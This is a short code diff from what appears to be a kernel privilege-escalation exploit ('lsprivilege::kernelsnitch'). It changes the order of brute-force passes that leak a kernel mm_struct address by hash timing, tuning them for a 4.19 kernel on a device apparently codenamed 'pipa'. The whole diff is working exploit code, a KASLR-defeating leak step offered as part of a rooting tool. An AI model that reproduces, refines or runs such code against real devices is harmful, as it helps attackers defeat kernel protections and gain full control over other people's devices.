@@ -646,11 +646,13 @@ namespace lsprivilege::kernelsnitch {
         if (ks->verbose) pr_info("start bruteforcing\n");
         lsprivilege::kernel::reset_cpu_pin();
 
-        /* k419 order: plain non-canonical scan first (4.19 kernels have no
-         * MTE; the canonical 16-tag variant is 16x the work) */
-        __run_mm_leak_pass(ks, 0, 1);
+        /* pipa: kernel addresses carry tag 0xf (top byte 0xff), so the
+         * canonical pass is the only one that can match them; the
+         * sweep_tags pass explicitly skips tag 15 and burns 15x the hash
+         * work for nothing on a no-MTE 4.19 kernel */
+        __run_mm_leak_pass(ks, 1, 0);
         if (!ks->found)
-            __run_mm_leak_pass(ks, 1, 0);
+            __run_mm_leak_pass(ks, 0, 0);
         ks->state = (ks->mm_struct == static_cast<size_t>(-1)) ? KERNELSNITCH_MM_NOT_FOUND : KERNELSNITCH_MM_FOUND;
         return ks->state == KERNELSNITCH_MM_FOUND ? 0 : -1;
     }
